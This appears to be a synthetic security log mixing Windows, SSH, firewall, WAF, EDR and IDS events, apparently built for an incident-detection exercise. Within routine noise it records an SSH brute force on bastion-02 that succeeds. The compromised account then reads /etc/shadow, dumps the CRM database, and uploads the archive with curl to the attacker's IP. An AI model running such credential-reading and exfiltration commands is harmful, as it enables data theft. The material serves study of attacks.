+2026-12-12T00:10:00Z WinEventLog host=FILE-SRV-01 HostIp=10.10.0.21 EventID=4672 SubjectUser=svc_backup Privileges=SeBackupPrivilege,SeRestorePrivilege
+2026-12-12T00:13:01Z WinEventLog host=SQL-02 HostIp=10.10.0.31 EventID=4624 LogonType=3 TargetUser=l.ivanova SourceIp=10.10.2.61 Process=User32
+2026-12-12T00:13:02Z WinEventLog host=WS-ACC-04 HostIp=10.10.2.14 EventID=4624 LogonType=3 TargetUser=r.vovk SourceIp=10.10.2.14 Process=User32
+2026-12-12T00:14:25Z WAF host=waf-02 action=BLOCK rule="SQLi attempt" src=141.98.11.70 uri=/api/login
+2026-12-12T00:14:26Z Firewall host=fw-edge-02 action=DENY src=92.63.197.61 dst=203.0.113.20 dport=22 proto=tcp
+2026-12-12T00:14:48Z WAF host=waf-02 action=BLOCK rule="SQLi attempt" src=179.43.180.108 uri=/api/login
+2026-12-12T00:15:45Z WinEventLog host=WS-DEV-02 HostIp=10.10.2.52 EventID=4624 LogonType=11 TargetUser=l.ivanova SourceIp=127.0.0.1 Process=User32
+2026-12-12T00:16:33Z Firewall host=fw-edge-02 action=DENY src=198.235.24.9 dst=203.0.113.20 dport=22 proto=tcp
+2026-12-12T00:17:32Z WAF host=waf-02 action=BLOCK rule="XSS attempt" src=92.63.197.61 uri=/api/login
+Dec 12 00:17:33 gitlab-01 CRON[28006]: (root) CMD (/usr/local/bin/backup-db.sh)
+2026-12-12T00:17:36Z WinEventLog host=FILE-SRV-01 HostIp=10.10.0.21 EventID=4634 LogonType=3 TargetUser=o.hrytsenko
+Dec 12 00:18:02 bastion-02 CRON[27023]: (root) CMD (/usr/local/bin/backup-db.sh)
+Dec 12 00:18:12 web-02 systemd[1]: Started Session 260 of user deploy.
+2026-12-12T00:20:17Z Firewall host=fw-edge-02 action=DENY src=92.63.197.61 dst=203.0.113.20 dport=445 proto=tcp
+Dec 12 00:21:00 gitlab-01 sshd[24626]: Accepted publickey for deploy from 10.10.3.5 port 43452 ssh2
+2026-12-12T00:21:07Z WinEventLog host=WS-HR-12 HostIp=10.10.2.61 EventID=4624 LogonType=11 TargetUser=v.tkachenko SourceIp=127.0.0.1 Process=User32
+2026-12-12T00:21:23Z WinEventLog host=WS-MKT-09 HostIp=10.10.2.29 EventID=4624 LogonType=2 TargetUser=s.moroz SourceIp=127.0.0.1 Process=User32
+2026-12-12T00:21:23Z WinEventLog host=WS-ACC-04 HostIp=10.10.2.14 EventID=4624 LogonType=3 TargetUser=k.savchuk SourceIp=10.10.2.52 Process=User32
+2026-12-12T00:21:54Z WinEventLog host=WS-HR-12 HostIp=10.10.2.61 EventID=4634 LogonType=3 TargetUser=l.ivanova
+2026-12-12T00:21:56Z WinEventLog host=WS-MKT-09 HostIp=10.10.2.29 EventID=4634 LogonType=3 TargetUser=v.tkachenko
+2026-12-12T00:21:59Z Firewall host=fw-edge-02 action=DENY src=198.235.24.9 dst=203.0.113.20 dport=23 proto=tcp
+2026-12-12T00:22:11Z Firewall host=fw-edge-02 action=DENY src=179.43.180.108 dst=203.0.113.20 dport=445 proto=tcp
+2026-12-12T00:24:18Z WinEventLog host=WS-HR-12 HostIp=10.10.2.61 EventID=4624 LogonType=3 TargetUser=k.savchuk SourceIp=10.10.2.29 Process=User32
+Dec 12 00:26:08 web-02 systemd[1]: Started Session 554 of user deploy.
+Dec 12 00:27:03 web-02 sshd[23150]: Failed password for invalid user admin from 141.98.11.70 port 39042 ssh2
+Dec 12 00:27:08 web-02 sshd[21934]: Failed password for invalid user test from 141.98.11.70 port 36063 ssh2
+Dec 12 00:27:15 web-02 sshd[28728]: Failed password for invalid user postgres from 141.98.11.70 port 38702 ssh2
+Dec 12 00:27:18 web-02 sshd[6131]: Failed password for invalid user admin from 141.98.11.70 port 37879 ssh2
+Dec 12 00:27:19 web-02 sshd[6633]: Failed password for invalid user ubuntu from 141.98.11.70 port 38014 ssh2
+Dec 12 00:27:27 web-02 sshd[13172]: Failed password for root from 141.98.11.70 port 41034 ssh2
+2026-12-12T00:27:45Z WinEventLog host=SQL-02 HostIp=10.10.0.31 EventID=4634 LogonType=2 TargetUser=o.hrytsenko
+Dec 12 00:29:06 gitlab-01 CRON[18809]: (root) CMD (/usr/local/bin/backup-db.sh)
+Dec 12 00:31:49 web-02 CRON[5909]: (root) CMD (/usr/local/bin/backup-db.sh)
+Dec 12 00:32:10 web-02 CRON[12991]: (root) CMD (/usr/local/bin/backup-db.sh)
+2026-12-12T00:32:10Z Firewall host=fw-edge-02 action=DENY src=45.95.147.22 dst=203.0.113.20 dport=3389 proto=tcp
+2026-12-12T00:33:57Z Firewall host=fw-edge-02 action=DENY src=179.43.180.108 dst=203.0.113.20 dport=445 proto=tcp
+2026-12-12T00:34:23Z WinEventLog host=WS-MKT-09 HostIp=10.10.2.29 EventID=4634 LogonType=2 TargetUser=s.moroz
+2026-12-12T00:34:31Z WinEventLog host=FILE-SRV-01 HostIp=10.10.0.21 EventID=4634 LogonType=3 TargetUser=v.tkachenko
+2026-12-12T00:35:45Z WAF host=waf-02 action=BLOCK rule="XSS attempt" src=198.235.24.9 uri=/api/login
+2026-12-12T00:36:20Z WinEventLog host=WS-DEV-02 HostIp=10.10.2.52 EventID=4625 LogonType=2 TargetUser=k.savchuk SourceIp=127.0.0.1 Status=0xC000006A
+2026-12-12T00:36:35Z WinEventLog host=WS-DEV-02 HostIp=10.10.2.52 EventID=4624 LogonType=2 TargetUser=k.savchuk SourceIp=127.0.0.1 Process=User32
+2026-12-12T00:37:07Z VPN host=vpn-gw-02 event=connect user=l.ivanova src=93.179.215.167 result=success
+Dec 12 00:38:05 web-02 sshd[19077]: Accepted publickey for deploy from 10.10.3.5 port 50128 ssh2
+2026-12-12T00:39:21Z WinEventLog host=WS-MKT-09 HostIp=10.10.2.29 EventID=4634 LogonType=11 TargetUser=o.hrytsenko
+2026-12-12T00:39:30Z WinEventLog host=WS-HR-12 HostIp=10.10.2.61 EventID=4624 LogonType=3 TargetUser=v.tkachenko SourceIp=10.10.2.52 Process=User32
+2026-12-12T00:39:30Z WinEventLog host=FILE-SRV-01 HostIp=10.10.0.21 EventID=4624 LogonType=3 TargetUser=s.moroz SourceIp=10.10.2.14 Process=User32
+Dec 12 00:39:34 gitlab-01 systemd[1]: Started Session 568 of user deploy.
+Dec 12 00:41:14 web-02 CRON[3350]: (root) CMD (/usr/local/bin/backup-db.sh)
+2026-12-12T00:41:25Z WinEventLog host=FILE-SRV-01 HostIp=10.10.0.21 EventID=4634 LogonType=3 TargetUser=n.lysenko
+Dec 12 00:43:00 web-02 systemd[1]: Started Session 446 of user deploy.
+2026-12-12T00:43:21Z WinEventLog host=SQL-02 HostIp=10.10.0.31 EventID=4624 LogonType=11 TargetUser=o.hrytsenko SourceIp=127.0.0.1 Process=User32
+2026-12-12T00:43:34Z WinEventLog host=FILE-SRV-01 HostIp=10.10.0.21 EventID=4624 LogonType=11 TargetUser=v.tkachenko SourceIp=127.0.0.1 Process=User32
+2026-12-12T00:45:05Z WinEventLog host=SQL-02 HostIp=10.10.0.31 EventID=4624 LogonType=3 TargetUser=r.vovk SourceIp=10.10.2.29 Process=User32
+2026-12-12T00:46:09Z EDR host=WS-MKT-09 alert="Adware detected: BrowserToolbar" action=quarantined severity=low file=C:\Users\n.lysenko\AppData\toolbar.exe
+2026-12-12T00:46:44Z WinEventLog host=FILE-SRV-01 HostIp=10.10.0.21 EventID=4634 LogonType=2 TargetUser=v.tkachenko
+2026-12-12T00:49:09Z EDR host=WS-MKT-09 alert="Adware detected: BrowserToolbar" action=quarantined severity=low file=C:\Users\n.lysenko\AppData\toolbar.exe
+2026-12-12T00:49:38Z WinEventLog host=WS-MKT-09 HostIp=10.10.2.29 EventID=4624 LogonType=3 TargetUser=n.lysenko SourceIp=10.10.2.14 Process=User32
+2026-12-12T00:50:33Z WinEventLog host=WS-MKT-09 HostIp=10.10.2.29 EventID=4634 LogonType=11 TargetUser=v.tkachenko
+Dec 12 00:50:51 web-02 sshd[2067]: Failed password for invalid user ubuntu from 92.63.197.61 port 35275 ssh2
+Dec 12 00:50:57 web-02 sshd[10821]: Failed password for root from 92.63.197.61 port 40105 ssh2
+Dec 12 00:51:03 web-02 sshd[10432]: Failed password for invalid user admin from 92.63.197.61 port 41339 ssh2
+Dec 12 00:51:06 web-02 sshd[7928]: Failed password for invalid user test from 92.63.197.61 port 49319 ssh2
+Dec 12 00:51:07 web-02 sshd[28608]: Failed password for invalid user test from 92.63.197.61 port 33580 ssh2
+Dec 12 00:51:15 web-02 CRON[17744]: (root) CMD (/usr/local/bin/backup-db.sh)
+Dec 12 00:51:36 web-02 sshd[25763]: Failed password for invalid user test from 92.63.197.61 port 57807 ssh2
+2026-12-12T00:52:09Z EDR host=WS-MKT-09 alert="Adware detected: BrowserToolbar" action=quarantined severity=low file=C:\Users\n.lysenko\AppData\toolbar.exe
+2026-12-12T00:52:13Z Firewall host=fw-edge-02 action=DENY src=198.235.24.9 dst=203.0.113.20 dport=3389 proto=tcp
+2026-12-12T00:52:17Z WinEventLog host=FILE-SRV-01 HostIp=10.10.0.21 EventID=4634 LogonType=3 TargetUser=n.lysenko
+2026-12-12T00:52:51Z WinEventLog host=SQL-02 HostIp=10.10.0.31 EventID=4634 LogonType=3 TargetUser=v.tkachenko
+2026-12-12T00:53:19Z WAF host=waf-02 action=BLOCK rule="Path traversal" src=92.63.197.61 uri=/api/login
+2026-12-12T00:54:08Z Firewall host=fw-edge-02 action=DENY src=92.63.197.61 dst=203.0.113.20 dport=23 proto=tcp
+2026-12-12T00:54:21Z WinEventLog host=FILE-SRV-01 HostIp=10.10.0.21 EventID=4634 LogonType=3 TargetUser=o.hrytsenko
+2026-12-12T00:55:05Z WAF host=waf-02 action=BLOCK rule="Log4Shell probe" src=198.235.24.9 uri=/api/login
+2026-12-12T00:55:09Z EDR host=WS-MKT-09 alert="Adware detected: BrowserToolbar" action=quarantined severity=low file=C:\Users\n.lysenko\AppData\toolbar.exe
+2026-12-12T00:56:00Z WinEventLog host=WS-MKT-09 HostIp=10.10.2.29 EventID=4624 LogonType=2 TargetUser=l.ivanova SourceIp=127.0.0.1 Process=User32
+Dec 12 00:56:26 bastion-02 systemd[1]: Started Session 383 of user deploy.
+2026-12-12T00:57:54Z WinEventLog host=WS-ACC-04 HostIp=10.10.2.14 EventID=4625 LogonType=2 TargetUser=k.savchuk SourceIp=127.0.0.1 Status=0xC000006A
+2026-12-12T00:58:09Z WinEventLog host=WS-ACC-04 HostIp=10.10.2.14 EventID=4624 LogonType=2 TargetUser=k.savchuk SourceIp=127.0.0.1 Process=User32
+2026-12-12T00:58:09Z EDR host=WS-MKT-09 alert="Adware detected: BrowserToolbar" action=quarantined severity=low file=C:\Users\n.lysenko\AppData\toolbar.exe
+2026-12-12T00:59:14Z VPN host=vpn-gw-02 event=connect user=s.moroz src=93.19.102.93 result=success
+Dec 12 01:00:03 web-02 sshd[8574]: Accepted publickey for deploy from 10.10.3.5 port 57429 ssh2
+2026-12-12T01:00:07Z WinEventLog host=WS-HR-12 HostIp=10.10.2.61 EventID=4634 LogonType=11 TargetUser=v.tkachenko
+2026-12-12T01:01:09Z EDR host=WS-MKT-09 alert="Adware detected: BrowserToolbar" action=quarantined severity=low file=C:\Users\n.lysenko\AppData\toolbar.exe
+2026-12-12T01:01:38Z WinEventLog host=WS-MKT-09 HostIp=10.10.2.29 EventID=4624 LogonType=2 TargetUser=s.moroz SourceIp=127.0.0.1 Process=User32
+2026-12-12T01:02:29Z WinEventLog host=WS-ACC-04 HostIp=10.10.2.14 EventID=4634 LogonType=2 TargetUser=r.vovk
+2026-12-12T01:03:15Z Firewall host=fw-edge-02 action=DENY src=92.63.197.61 dst=203.0.113.20 dport=3389 proto=tcp
+2026-12-12T01:03:21Z WinEventLog host=WS-DEV-02 HostIp=10.10.2.52 EventID=4625 LogonType=2 TargetUser=n.lysenko SourceIp=127.0.0.1 Status=0xC000006A
+2026-12-12T01:03:36Z WinEventLog host=WS-DEV-02 HostIp=10.10.2.52 EventID=4624 LogonType=2 TargetUser=n.lysenko SourceIp=127.0.0.1 Process=User32
+2026-12-12T01:03:40Z Firewall host=fw-edge-02 action=DENY src=198.235.24.9 dst=203.0.113.20 dport=5900 proto=tcp
+2026-12-12T01:04:09Z EDR host=WS-MKT-09 alert="Adware detected: BrowserToolbar" action=quarantined severity=low file=C:\Users\n.lysenko\AppData\toolbar.exe
+2026-12-12T01:05:00Z WinEventLog host=WS-MKT-09 HostIp=10.10.2.29 EventID=4634 LogonType=2 TargetUser=l.ivanova
+Dec 12 01:05:00 bastion-02 sshd[11741]: Failed password for invalid user ubuntu from 103.251.167.20 port 40667 ssh2
+Dec 12 01:05:04 bastion-02 sshd[12273]: Failed password for invalid user ubuntu from 103.251.167.20 port 50900 ssh2
+Dec 12 01:05:08 bastion-02 sshd[14791]: Failed password for invalid user admin from 103.251.167.20 port 41038 ssh2
+Dec 12 01:05:12 bastion-02 sshd[6021]: Failed password for invalid user admin from 103.251.167.20 port 59583 ssh2
+Dec 12 01:05:16 bastion-02 sshd[20941]: Failed password for root from 103.251.167.20 port 44928 ssh2
+Dec 12 01:05:20 bastion-02 sshd[1148]: Failed password for root from 103.251.167.20 port 52282 ssh2
+Dec 12 01:05:24 bastion-02 sshd[26581]: Failed password for invalid user admin from 103.251.167.20 port 50630 ssh2
+Dec 12 01:05:28 bastion-02 sshd[10694]: Failed password for invalid user ubuntu from 103.251.167.20 port 40148 ssh2
+Dec 12 01:05:32 bastion-02 sshd[29271]: Failed password for deploy from 103.251.167.20 port 44691 ssh2
+Dec 12 01:05:36 bastion-02 sshd[15595]: Failed password for root from 103.251.167.20 port 55704 ssh2
+Dec 12 01:05:40 bastion-02 sshd[19078]: Failed password for invalid user ubuntu from 103.251.167.20 port 45750 ssh2
+Dec 12 01:05:44 bastion-02 sshd[16051]: Failed password for deploy from 103.251.167.20 port 43119 ssh2
+Dec 12 01:05:48 bastion-02 sshd[6268]: Failed password for root from 103.251.167.20 port 36885 ssh2
+Dec 12 01:05:52 bastion-02 sshd[13738]: Failed password for invalid user ubuntu from 103.251.167.20 port 40802 ssh2
+Dec 12 01:05:56 bastion-02 sshd[28858]: Failed password for invalid user admin from 103.251.167.20 port 41058 ssh2
+Dec 12 01:06:00 bastion-02 sshd[3731]: Failed password for root from 103.251.167.20 port 30665 ssh2
+Dec 12 01:06:04 bastion-02 sshd[1380]: Failed password for invalid user admin from 103.251.167.20 port 43369 ssh2
+Dec 12 01:06:08 bastion-02 sshd[19492]: Failed password for deploy from 103.251.167.20 port 41986 ssh2
+Dec 12 01:06:12 bastion-02 sshd[2538]: Failed password for root from 103.251.167.20 port 54094 ssh2
+Dec 12 01:06:16 bastion-02 sshd[15522]: Failed password for invalid user ubuntu from 103.251.167.20 port 52958 ssh2
+Dec 12 01:06:20 bastion-02 sshd[10029]: Failed password for invalid user ubuntu from 103.251.167.20 port 42908 ssh2
+Dec 12 01:06:24 bastion-02 sshd[16513]: Failed password for invalid user admin from 103.251.167.20 port 35023 ssh2
+Dec 12 01:06:28 bastion-02 sshd[2489]: Failed password for root from 103.251.167.20 port 47579 ssh2
+Dec 12 01:06:32 bastion-02 sshd[18756]: Failed password for root from 103.251.167.20 port 51509 ssh2
+2026-12-12T01:06:34Z WinEventLog host=SQL-02 HostIp=10.10.0.31 EventID=4624 LogonType=3 TargetUser=n.lysenko SourceIp=10.10.2.29 Process=User32
+Dec 12 01:06:36 bastion-02 sshd[5081]: Failed password for invalid user admin from 103.251.167.20 port 54629 ssh2
+Dec 12 01:06:40 bastion-02 sshd[11508]: Failed password for invalid user ubuntu from 103.251.167.20 port 45766 ssh2
+Dec 12 01:06:44 bastion-02 sshd[26376]: Failed password for deploy from 103.251.167.20 port 46303 ssh2
+Dec 12 01:06:48 bastion-02 sshd[29372]: Failed password for deploy from 103.251.167.20 port 42016 ssh2
+Dec 12 01:06:52 bastion-02 sshd[20313]: Failed password for deploy from 103.251.167.20 port 52950 ssh2
+Dec 12 01:06:56 bastion-02 sshd[5859]: Failed password for invalid user ubuntu from 103.251.167.20 port 39309 ssh2
+2026-12-12T01:07:00Z WinEventLog host=WS-HR-12 HostIp=10.10.2.61 EventID=4624 LogonType=3 TargetUser=k.savchuk SourceIp=10.10.2.52 Process=User32
+Dec 12 01:07:00 bastion-02 sshd[15863]: Failed password for invalid user admin from 103.251.167.20 port 45196 ssh2
+Dec 12 01:07:04 bastion-02 sshd[28293]: Failed password for deploy from 103.251.167.20 port 39443 ssh2
+Dec 12 01:07:08 bastion-02 sshd[1086]: Failed password for root from 103.251.167.20 port 41602 ssh2
+2026-12-12T01:07:09Z EDR host=WS-MKT-09 alert="Adware detected: BrowserToolbar" action=quarantined severity=low file=C:\Users\n.lysenko\AppData\toolbar.exe
+Dec 12 01:07:12 bastion-02 sshd[3103]: Failed password for root from 103.251.167.20 port 49980 ssh2
+Dec 12 01:07:16 bastion-02 sshd[24314]: Failed password for root from 103.251.167.20 port 42752 ssh2
+Dec 12 01:07:20 bastion-02 sshd[1664]: Failed password for invalid user admin from 103.251.167.20 port 47852 ssh2
+Dec 12 01:07:24 bastion-02 sshd[11124]: Failed password for deploy from 103.251.167.20 port 52682 ssh2
+2026-12-12T01:07:27Z Firewall host=fw-edge-02 action=DENY src=141.98.11.70 dst=203.0.113.20 dport=445 proto=tcp
+Dec 12 01:07:28 bastion-02 sshd[26917]: Failed password for root from 103.251.167.20 port 55957 ssh2
+Dec 12 01:07:32 bastion-02 sshd[14038]: Failed password for deploy from 103.251.167.20 port 43543 ssh2
+2026-12-12T01:07:36Z WinEventLog host=SQL-02 HostIp=10.10.0.31 EventID=4624 LogonType=3 TargetUser=r.vovk SourceIp=10.10.2.61 Process=User32
+Dec 12 01:07:36 bastion-02 sshd[14762]: Failed password for root from 103.251.167.20 port 42417 ssh2
+Dec 12 01:07:40 bastion-02 sshd[14032]: Failed password for root from 103.251.167.20 port 43663 ssh2
+Dec 12 01:07:44 bastion-02 sshd[1246]: Failed password for invalid user ubuntu from 103.251.167.20 port 50255 ssh2
+Dec 12 01:07:48 bastion-02 sshd[10407]: Failed password for deploy from 103.251.167.20 port 59294 ssh2
+Dec 12 01:07:52 bastion-02 sshd[24161]: Failed password for invalid user admin from 103.251.167.20 port 38536 ssh2
+Dec 12 01:07:56 bastion-02 sshd[6538]: Failed password for invalid user admin from 103.251.167.20 port 36470 ssh2
+Dec 12 01:08:00 bastion-02 sshd[1423]: Failed password for invalid user admin from 103.251.167.20 port 42004 ssh2
+Dec 12 01:08:04 bastion-02 sshd[19607]: Failed password for root from 103.251.167.20 port 56840 ssh2
+Dec 12 01:08:08 bastion-02 sshd[20585]: Failed password for invalid user ubuntu from 103.251.167.20 port 32557 ssh2
+Dec 12 01:08:28 gitlab-01 CRON[27000]: (root) CMD (/usr/local/bin/backup-db.sh)
+Dec 12 01:08:32 bastion-02 sshd[24426]: Accepted password for deploy from 103.251.167.20 port 51522 ssh2
+2026-12-12T01:09:21Z WAF host=waf-02 action=BLOCK rule="SQLi attempt" src=141.98.11.70 uri=/api/login
+2026-12-12T01:09:59Z Firewall host=fw-edge-02 action=DENY src=45.95.147.22 dst=203.0.113.20 dport=23 proto=tcp
+2026-12-12T01:10:00Z WinEventLog host=FILE-SRV-01 HostIp=10.10.0.21 EventID=4624 LogonType=5 TargetUser=svc_backup SourceIp=- Process=Advapi
+2026-12-12T01:10:00Z WinEventLog host=FILE-SRV-01 HostIp=10.10.0.21 EventID=4672 SubjectUser=svc_backup Privileges=SeBackupPrivilege,SeRestorePrivilege
+2026-12-12T01:10:09Z EDR host=WS-MKT-09 alert="Adware detected: BrowserToolbar" action=quarantined severity=low file=C:\Users\n.lysenko\AppData\toolbar.exe
+Dec 12 01:10:32 bastion-02 sudo:   deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/cat /etc/shadow
+2026-12-12T01:11:39Z WinEventLog host=SQL-02 HostIp=10.10.0.31 EventID=4634 LogonType=3 TargetUser=v.tkachenko
+Dec 12 01:11:44 bastion-02 CRON[16242]: (root) CMD (/usr/local/bin/backup-db.sh)
+2026-12-12T01:12:02Z WinEventLog host=WS-ACC-04 HostIp=10.10.2.14 EventID=4634 LogonType=3 TargetUser=r.vovk
+Dec 12 01:12:33 bastion-02 CRON[17258]: (root) CMD (/usr/local/bin/backup-db.sh)
+2026-12-12T01:13:09Z EDR host=WS-MKT-09 alert="Adware detected: BrowserToolbar" action=quarantined severity=low file=C:\Users\n.lysenko\AppData\toolbar.exe
+Dec 12 01:13:32 bastion-02 sudo:   deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/pg_dump -h 10.10.0.31 -U postgres crm -f /tmp/.c.sql
+Dec 12 01:13:34 web-02 sshd[5373]: Accepted publickey for deploy from 10.10.3.5 port 43262 ssh2
+2026-12-12T01:13:49Z Firewall host=fw-edge-02 action=DENY src=45.95.147.22 dst=203.0.113.20 dport=5900 proto=tcp
+2026-12-12T01:14:40Z Firewall host=fw-edge-02 action=DENY src=193.142.146.35 dst=203.0.113.20 dport=445 proto=tcp
+2026-12-12T01:14:49Z WAF host=waf-02 action=BLOCK rule="Path traversal" src=179.43.180.108 uri=/api/login
+2026-12-12T01:15:25Z WAF host=waf-02 action=BLOCK rule="SQLi attempt" src=141.98.11.70 uri=/api/login
+2026-12-12T01:16:09Z EDR host=WS-MKT-09 alert="Adware detected: BrowserToolbar" action=quarantined severity=low file=C:\Users\n.lysenko\AppData\toolbar.exe
+Dec 12 01:16:32 bastion-02 sudo:   deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/tar czf /tmp/.c.tgz /tmp/.c.sql
+2026-12-12T01:16:34Z WinEventLog host=WS-DEV-02 HostIp=10.10.2.52 EventID=4625 LogonType=2 TargetUser=n.lysenko SourceIp=127.0.0.1 Status=0xC000006A
+2026-12-12T01:16:49Z WinEventLog host=WS-DEV-02 HostIp=10.10.2.52 EventID=4624 LogonType=2 TargetUser=n.lysenko SourceIp=127.0.0.1 Process=User32
+2026-12-12T01:18:55Z Firewall host=fw-edge-02 action=DENY src=45.95.147.22 dst=203.0.113.20 dport=5900 proto=tcp
+2026-12-12T01:19:09Z EDR host=WS-MKT-09 alert="Adware detected: BrowserToolbar" action=quarantined severity=low file=C:\Users\n.lysenko\AppData\toolbar.exe
+2026-12-12T01:19:22Z WinEventLog host=SQL-02 HostIp=10.10.0.31 EventID=4624 LogonType=3 TargetUser=r.vovk SourceIp=10.10.2.14 Process=User32
+Dec 12 01:19:32 bastion-02 sudo:   deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/curl -T /tmp/.c.tgz http://103.251.167.20:8443/up
+2026-12-12T01:19:45Z WinEventLog host=WS-MKT-09 HostIp=10.10.2.29 EventID=4624 LogonType=3 TargetUser=k.savchuk SourceIp=10.10.2.61 Process=User32
+2026-12-12T01:20:32Z Firewall host=fw-edge-02 action=ALLOW src=10.10.3.5 dst=103.251.167.20 dport=8443 proto=tcp bytes=2147483648
+2026-12-12T01:20:32Z IDS host=ids-02 alert="Large outbound transfer to rare external IP" severity=high src=10.10.3.5 dst=103.251.167.20
+2026-12-12T01:20:45Z WinEventLog host=WS-DEV-02 HostIp=10.10.2.52 EventID=4634 LogonType=11 TargetUser=l.ivanova
+2026-12-12T01:21:11Z WinEventLog host=WS-HR-12 HostIp=10.10.2.61 EventID=4634 LogonType=2 TargetUser=n.lysenko
+2026-12-12T01:21:11Z Firewall host=fw-edge-02 action=DENY src=92.63.197.61 dst=203.0.113.20 dport=22 proto=tcp
+2026-12-12T01:21:34Z WinEventLog host=SQL-02 HostIp=10.10.0.31 EventID=4634 LogonType=3 TargetUser=n.lysenko
+2026-12-12T01:21:48Z WinEventLog host=FILE-SRV-01 HostIp=10.10.0.21 EventID=4624 LogonType=2 TargetUser=l.ivanova SourceIp=127.0.0.1 Process=User32
+2026-12-12T01:22:09Z EDR host=WS-MKT-09 alert="Adware detected: BrowserToolbar" action=quarantined severity=low file=C:\Users\n.lysenko\AppData\toolbar.exe
+2026-12-12T01:23:11Z Firewall host=fw-edge-02 action=DENY src=193.142.146.35 dst=203.0.113.20 dport=3389 proto=tcp
+2026-12-12T01:23:19Z WinEventLog host=WS-DEV-02 HostIp=10.10.2.52 EventID=4624 LogonType=3 TargetUser=r.vovk SourceIp=10.10.2.29 Process=User32
+Dec 12 01:25:04 bastion-02 systemd[1]: Started Session 127 of user deploy.
+2026-12-12T01:25:05Z Firewall host=fw-edge-02 action=DENY src=92.63.197.61 dst=203.0.113.20 dport=445 proto=tcp
+2026-12-12T01:25:09Z EDR host=WS-MKT-09 alert="Adware detected: BrowserToolbar" action=quarantined severity=low file=C:\Users\n.lysenko\AppData\toolbar.exe
+2026-12-12T01:27:15Z VPN host=vpn-gw-02 event=connect user=o.hrytsenko src=93.38.192.233 result=success
+2026-12-12T01:27:30Z WinEventLog host=WS-ACC-04 HostIp=10.10.2.14 EventID=4624 LogonType=3 TargetUser=v.tkachenko SourceIp=10.10.2.29 Process=User32
+2026-12-12T01:28:09Z EDR host=WS-MKT-09 alert="Adware detected: BrowserToolbar" action=quarantined severity=low file=C:\Users\n.lysenko\AppData\toolbar.exe
+2026-12-12T01:28:44Z WinEventLog host=WS-DEV-02 HostIp=10.10.2.52 EventID=4624 LogonType=3 TargetUser=k.savchuk SourceIp=10.10.2.14 Process=User32
+2026-12-12T01:29:33Z WinEventLog host=WS-DEV-02 HostIp=10.10.2.52 EventID=4624 LogonType=3 TargetUser=o.hrytsenko SourceIp=10.10.2.14 Process=User32
+2026-12-12T01:29:48Z WinEventLog host=WS-HR-12 HostIp=10.10.2.61 EventID=4624 LogonType=3 TargetUser=s.moroz SourceIp=10.10.2.52 Process=User32
+2026-12-12T01:29:59Z WinEventLog host=FILE-SRV-01 HostIp=10.10.0.21 EventID=4624 LogonType=2 TargetUser=k.savchuk SourceIp=127.0.0.1 Process=User32
+2026-12-12T01:30:09Z WAF host=waf-02 action=BLOCK rule="XSS attempt" src=92.63.197.61 uri=/api/login
+2026-12-12T01:31:09Z EDR host=WS-MKT-09 alert="Adware detected: BrowserToolbar" action=quarantined severity=low file=C:\Users\n.lysenko\AppData\toolbar.exe
+2026-12-12T01:32:26Z WinEventLog host=WS-MKT-09 HostIp=10.10.2.29 EventID=4625 LogonType=2 TargetUser=r.vovk SourceIp=127.0.0.1 Status=0xC000006A
+2026-12-12T01:32:41Z WinEventLog host=WS-MKT-09 HostIp=10.10.2.29 EventID=4624 LogonType=2 TargetUser=r.vovk SourceIp=127.0.0.1 Process=User32
+Dec 12 01:32:59 bastion-02 sshd[19632]: Accepted publickey for deploy from 10.10.3.5 port 54945 ssh2
+2026-12-12T01:33:20Z WinEventLog host=FILE-SRV-01 HostIp=10.10.0.21 EventID=4624 LogonType=3 TargetUser=l.ivanova SourceIp=10.10.2.52 Process=User32
+2026-12-12T01:33:30Z Firewall host=fw-edge-02 action=DENY src=92.63.197.61 dst=203.0.113.20 dport=3389 proto=tcp
+Dec 12 01:33:35 web-02 sshd[22039]: Accepted publickey for deploy from 10.10.3.5 port 40003 ssh2
+2026-12-12T01:34:06Z WinEventLog host=SQL-02 HostIp=10.10.0.31 EventID=4624 LogonType=2 TargetUser=n.lysenko SourceIp=127.0.0.1 Process=User32
+2026-12-12T01:34:09Z EDR host=WS-MKT-09 alert="Adware detected: BrowserToolbar" action=quarantined severity=low file=C:\Users\n.lysenko\AppData\toolbar.exe
+2026-12-12T01:35:01Z WinEventLog host=SQL-02 HostIp=10.10.0.31 EventID=4634 LogonType=3 TargetUser=l.ivanova
+2026-12-12T01:35:02Z WAF host=waf-02 action=BLOCK rule="Path traversal" src=193.142.146.35 uri=/api/login
+2026-12-12T01:35:24Z VPN host=vpn-gw-02 event=connect user=s.moroz src=93.173.210.178 result=success
+2026-12-12T01:35:27Z WinEventLog host=FILE-SRV-01 HostIp=10.10.0.21 EventID=4634 LogonType=3 TargetUser=v.tkachenko
+2026-12-12T01:35:39Z Firewall host=fw-edge-02 action=DENY src=193.142.146.35 dst=203.0.113.20 dport=5900 proto=tcp
+2026-12-12T01:37:00Z Firewall host=fw-edge-02 action=DENY src=45.95.147.22 dst=203.0.113.20 dport=23 proto=tcp
+2026-12-12T01:37:09Z EDR host=WS-MKT-09 alert="Adware detected: BrowserToolbar" action=quarantined severity=low file=C:\Users\n.lysenko\AppData\toolbar.exe
+2026-12-12T01:37:30Z WinEventLog host=FILE-SRV-01 HostIp=10.10.0.21 EventID=4634 LogonType=3 TargetUser=s.moroz
+2026-12-12T01:37:56Z WinEventLog host=WS-HR-12 HostIp=10.10.2.61 EventID=4624 LogonType=11 TargetUser=l.ivanova SourceIp=127.0.0.1 Process=User32
+2026-12-12T01:39:50Z WinEventLog host=SQL-02 HostIp=10.10.0.31 EventID=4624 LogonType=3 TargetUser=k.savchuk SourceIp=10.10.2.61 Process=User32
+2026-12-12T01:40:09Z EDR host=WS-MKT-09 alert="Adware detected: BrowserToolbar" action=quarantined severity=low file=C:\Users\n.lysenko\AppData\toolbar.exe
+2026-12-12T01:41:29Z Firewall host=fw-edge-02 action=DENY src=198.235.24.9 dst=203.0.113.20 dport=5900 proto=tcp
+2026-12-12T01:41:42Z Firewall host=fw-edge-02 action=DENY src=92.63.197.61 dst=203.0.113.20 dport=22 proto=tcp
+2026-12-12T01:41:46Z VPN host=vpn-gw-02 event=connect user=l.ivanova src=93.14.142.90 result=success
